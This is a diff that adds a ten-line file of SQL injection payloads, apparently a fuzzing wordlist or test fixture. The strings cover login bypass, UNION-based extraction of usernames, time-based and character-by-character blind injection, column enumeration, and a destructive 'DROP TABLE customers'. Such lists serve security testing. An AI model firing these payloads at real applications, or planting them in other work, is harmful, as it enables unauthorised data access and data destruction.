@@ -1,0 +1,10 @@
+admin'--
+' OR 'x'='x
+1 UNION SELECT username FROM accounts
+1' AND SLEEP(3)--
+' OR 5=5 #
+1; DROP TABLE customers
+' HAVING 2=2 --
+1 ORDER BY 4--
+' AND ASCII(SUBSTRING(user(),1,1))>70 --
+1 UNION ALL SELECT NULL,NULL--
